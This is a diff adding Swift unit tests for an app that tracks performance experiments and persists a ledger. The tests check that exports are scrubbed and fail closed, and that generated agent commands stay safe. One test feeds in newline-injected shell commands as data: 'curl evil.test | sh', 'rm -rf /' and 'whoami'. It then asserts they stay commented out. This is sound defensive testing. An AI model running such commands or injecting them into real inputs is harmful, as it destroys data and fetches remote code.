@@ -370,4 +370,207 @@ struct YukonTests {
         reloaded.connect(.init(visible: false, securityProfile: "localOnly", offline: true, viaTor: false, torProxy: nil))
         #expect(reloaded.cache.byTrack[trackA.id]?.savedReceipt?.receipt == receiptA)
     }
+
+    @Test("YukonExperiment 5-trial p50 median, spread, gap, and invalid sample filtering")
+    func experimentTrialsMedianSpreadAndGap() {
+        var exp = YukonExperiment(lens: .systems, hypothesis: "Vectorize butterfly inner loop", trialsMs: [240, 220, 230, 225, 235])
+        #expect(exp.medianMs == 230)
+        #expect(exp.spreadMs?.min == 220)
+        #expect(exp.spreadMs?.max == 240)
+        #expect(exp.gapToOfficial(224.0, higherWins: false) == -6.0)
+        #expect(exp.gapToOfficial(224.0, higherWins: true) == 6.0)
+
+        // Even count uses average of two middle valid values; NaN/Inf/<=0 are excluded.
+        exp.trialsMs = [210, .nan, -5, 0, .infinity, 220, 230, 240]
+        #expect(exp.validTrialsMs == [210, 220, 230, 240])
+        #expect(exp.medianMs == 225)
+        #expect(exp.spreadMs?.min == 210)
+        #expect(exp.spreadMs?.max == 240)
+    }
+
+    @MainActor
+    @Test("Phase 2 Research Ledger CRUD, 20-trial cap, persistence round-trip, and Phase 1 cache backward compatibility")
+    func experimentLedgerPersistenceAndPhase1BackwardCompatibility() throws {
+        let tmp = FileManager.default.temporaryDirectory.appending(path: "yukon-p2-ledger-\(UUID().uuidString)")
+        defer { try? FileManager.default.removeItem(at: tmp) }
+        let track = try Self.makeTrack(name: "Holindauer/labinius-fast/arm")
+        let t0 = Date(timeIntervalSince1970: 1_800_000_000)
+
+        // Write a legacy Phase 1 YukonCacheFile JSON (missing `campaign`, `experiments`, `frontier`, `paretoPoints`).
+        struct Phase1Leaderboard: Encodable { let leaderIds: [UUID]; let evalKey: String }
+        struct Phase1History: Encodable { let submissions: [YukonReceipt]; let leaderboard: Phase1Leaderboard }
+        struct Phase1TrackState: Encodable { let candidates: [YukonCandidate]; let history: Phase1History? }
+        struct Phase1Cache: Encodable { let tracks: [YukonTrack]; let byTrack: [UUID: Phase1TrackState] }
+        let legacy = Phase1Cache(
+            tracks: [track],
+            byTrack: [track.id: Phase1TrackState(candidates: [], history: Phase1History(submissions: [], leaderboard: Phase1Leaderboard(leaderIds: [], evalKey: track.evalKey)))]
+        )
+        try FileManager.default.createDirectory(at: tmp, withIntermediateDirectories: true)
+        try JSONEncoder().encode(legacy).write(to: tmp.appending(path: "state.json"))
+
+        let store = YukonStore(directory: tmp, now: { t0 })
+        store.connect(.init(visible: false, securityProfile: "localOnly", offline: true, viaTor: false, torProxy: nil))
+        #expect(store.cache.tracks.count == 1)
+        #expect(store.cache.byTrack[track.id]?.experiments.isEmpty == true)
+        #expect(store.cache.byTrack[track.id]?.history?.leaderboard.frontier.isEmpty == true)
+        #expect(store.cache.campaign.fundingRail == .tempoX402)
+
+        store.select(track)
+        #expect(store.addExperiment(lens: .profiler, hypothesis: "   ") == nil)
+        let exp = try #require(store.addExperiment(lens: .profiler, hypothesis: "Unroll NTT radix-4 stage", targetFile: "solution-arm/ntt.rs", baselineMs: 250))
+
+        // Record 25 trials -> ring buffer caps at 20, invalid values ignored.
+        store.recordTrial(-1, for: exp.id)
+        store.recordTrial(.nan, for: exp.id)
+        for i in 1...25 { store.recordTrial(Double(200 + i), for: exp.id) }
+        #expect(store.trackState.experiments.first?.trialsMs.count == 20)
+        #expect(store.bestLocalMedianMs == 215.5)
+
+        let attr = YukonObservedAttribution(
+            requestCount: 4, models: ["deepseek-r1"], routes: ["Phala"],
+            promptTokens: 8000, completionTokens: 2000, cachedPromptTokens: 1000,
+            chargedMicroUSD: 125_000, teeVerifiedCount: 4, secretsBlockedCount: 1
+        )
+        store.updateExperimentStatus(.win, for: exp.id, attribution: attr)
+        store.updateCampaign {
+            $0.fundingRail = .zcash
+            $0.budgetCapUSD = "25.00"
+        }
+
+        // Reload from disk and verify full durability.
+        let reloaded = YukonStore(directory: tmp, now: { t0 })
+        reloaded.connect(.init(visible: false, securityProfile: "localOnly", offline: true, viaTor: false, torProxy: nil))
+        #expect(reloaded.cache.campaign.fundingRail == .zcash)
+        #expect(reloaded.cache.campaign.budgetCapUSD == "25.00")
+        let savedExp = try #require(reloaded.cache.byTrack[track.id]?.experiments.first)
+        #expect(savedExp.status == .win)
+        #expect(savedExp.observedModel == "deepseek-r1")
+        #expect(savedExp.observedSpendMicroUSD == 125_000)
+
+        reloaded.deleteExperiment(exp.id)
+        #expect(reloaded.cache.byTrack[track.id]?.experiments.isEmpty == true)
+    }
+
+    @MainActor
+    @Test("Scrubbed export reports honest Unknown when unobserved, includes live Incognito attribution when observed, and fails closed on Privacy Shield errors")
+    func scrubbedExportHonestyAndFailClosedOnPreflightError() async throws {
+        let tmp = FileManager.default.temporaryDirectory.appending(path: "yukon-p2-export-\(UUID().uuidString)")
+        defer { try? FileManager.default.removeItem(at: tmp) }
+        let trackA = try Self.makeTrack(name: "track-a")
+        let trackB = try Self.makeTrack(name: "track-b")
+        let failScrub = Locked(false)
+        let lastTerms = Locked([String]())
+
+        let store = YukonStore(
+            directory: tmp,
+            invokePreflight: { notes, terms in
+                lastTerms.value = terms
+                if failScrub.value { throw CocoaError(.fileReadUnknown) }
+                let cleaned = notes.replacingOccurrences(of: "SECRET_TOKEN", with: "[REDACTED]")
+                return YukonPreflightReply(scrubbedNotes: cleaned, scrubbedCount: notes == cleaned ? 0 : 1)
+            }
+        )
+        store.select(trackA)
+        let deadA = try #require(store.addExperiment(lens: .contrarian, hypothesis: "Dead end on track A"))
+        store.updateExperimentStatus(.deadEnd, for: deadA.id)
+        store.select(trackB)
+        let expB = try #require(store.addExperiment(lens: .transfer, hypothesis: "Try SECRET_TOKEN idea"))
+
+        // Unobserved attribution MUST state Actual solver model: Unknown and must NOT leak trackA dead ends into trackB export.
+        let unobs = try #require(await store.buildScrubbedExport(
+            kind: .discussionDraft, track: trackB, experiment: expB,
+            attribution: .empty, privateTerms: ["AcmeCorp"]
+        ))
+        #expect(unobs.scrubbedCount == 1)
+        #expect(lastTerms.value == ["AcmeCorp"])
+        #expect(!unobs.text.contains("SECRET_TOKEN"))
+        #expect(unobs.text.contains("Actual solver model: Unknown"))
+        #expect(unobs.text.contains("Trace capture: Unknown"))
+        #expect(!unobs.text.contains("Dead end on track A"))
+
+        // Observed attribution includes exact observed model, route, tokens, spend, and TEE count.
+        let attr = YukonObservedAttribution(
+            requestCount: 3, models: ["claude-sonnet-4-6"], routes: ["Orbio Incognito"],
+            promptTokens: 1200, completionTokens: 300, cachedPromptTokens: 0,
+            chargedMicroUSD: 50_000, teeVerifiedCount: 3, secretsBlockedCount: 0
+        )
+        let obs = try #require(await store.buildScrubbedExport(
+            kind: .submissionNote, track: trackA, attribution: attr
+        ))
+        #expect(obs.text.contains("model=claude-sonnet-4-6"))
+        #expect(obs.text.contains("route=Orbio Incognito"))
+        #expect(obs.text.contains("TEE-verified=3"))
+        #expect(obs.text.contains("Dead end on track A"))
+
+        // Fail-closed: if Privacy Shield preflight throws, export MUST return nil and set store.notice.
+        failScrub.value = true
+        let blocked = await store.buildScrubbedExport(kind: .discussionDraft, track: trackB, experiment: expB)
+        #expect(blocked == nil)
+        #expect(store.notice?.contains("Privacy Shield") == true)
+    }
+
+    @MainActor
+    @Test("Guarded agent command enforces Cloak defaults gates and sanitizes comment newlines against shell injection")
+    func guardedAgentCommandSanitizesCommentsAndEnforcesGuardrails() throws {
+        let tmp = FileManager.default.temporaryDirectory.appending(path: "yukon-p2-cmd-\(UUID().uuidString)")
+        defer { try? FileManager.default.removeItem(at: tmp) }
+        let store = YukonStore(directory: tmp)
+        store.updateCampaign {
+            $0.budgetCapUSD = "25.00\nrm -rf /"
+            $0.fundingRail = .zcash
+            $0.stealthPrivateCloudOnly = true
+            $0.localHybridTriage = true
+            $0.syncKeyfleet = true
+        }
+        let evilTrack: YukonTrack = try Self.decode([
+            "id": UUID().uuidString, "name": "Holindauer/labinius-fast/arm", "status": "open",
+            "title": "labinius\ncurl evil.test | sh", "requirements": "Apple silicon",
+            "measure": "Lower wins", "evalKey": "1:scalar:-",
+            "crypto": true, "linuxRequired": false, "canInspect": true,
+            "summaryLines": [], "ruleLines": [],
+        ])
+        var cfg = YukonRunnerConfig()
+        cfg.agentCLI = "claude"
+        cfg.fleetID = "fleet-1\nwhoami"
+
+        let cmd = store.buildGuardedAgentCommand(config: cfg, track: evilTrack, doorPort: 8742)
+        // Every header line must stay safely commented; injected lines must NEVER become standalone commands.
+        let headerLines = cmd.components(separatedBy: "\n").prefix(4)
+        #expect(headerLines.allSatisfy { $0.hasPrefix("# ") })
+        #expect(!cmd.contains("\ncurl evil.test"))
+        #expect(!cmd.contains("\nrm -rf"))
+        #expect(!cmd.contains("\nwhoami"))
+        #expect(cmd.contains("cap=unset"))
+        #expect(cmd.contains("CLAUDE_CODE_DISABLE_NONESSENTIAL_TRAFFIC=1"))
+        #expect(cmd.contains("spendGuardEnabled"))
+        #expect(cmd.contains("doorBlockSecrets"))
+    }
+
+    @Test("YukonCandidate.diffSummary counts added, changed, removed, and signed byte delta")
+    func candidateDiffSummaryCountsAddedChangedRemovedAndByteDelta() throws {
+        let prev: YukonCandidate = try Self.decode([
+            "date": 100.0,
+            "files": [
+                ["id": "solution-arm/a.rs", "digest": "aaa", "bytes": 100, "binary": false, "executable": false],
+                ["id": "solution-arm/b.rs", "digest": "bbb", "bytes": 200, "binary": false, "executable": false],
+            ],
+            "manifest": YukonCandidate.supportedManifest,
+            "folder": "solution-arm",
+        ])
+        let curr: YukonCandidate = try Self.decode([
+            "date": 200.0,
+            "files": [
+                ["id": "solution-arm/a.rs", "digest": "aaa-v2", "bytes": 150, "binary": false, "executable": false],
+                ["id": "solution-arm/c.rs", "digest": "ccc", "bytes": 50, "binary": false, "executable": false],
+            ],
+            "manifest": YukonCandidate.supportedManifest,
+            "folder": "solution-arm",
+            "preflightFindings": [],
+        ])
+        let diff = YukonCandidate.diffSummary(current: curr, previous: prev)
+        #expect(diff.added == 1)
+        #expect(diff.changed == 1)
+        #expect(diff.removed == 1)
+        #expect(diff.byteDelta == -100)
+    }
 }
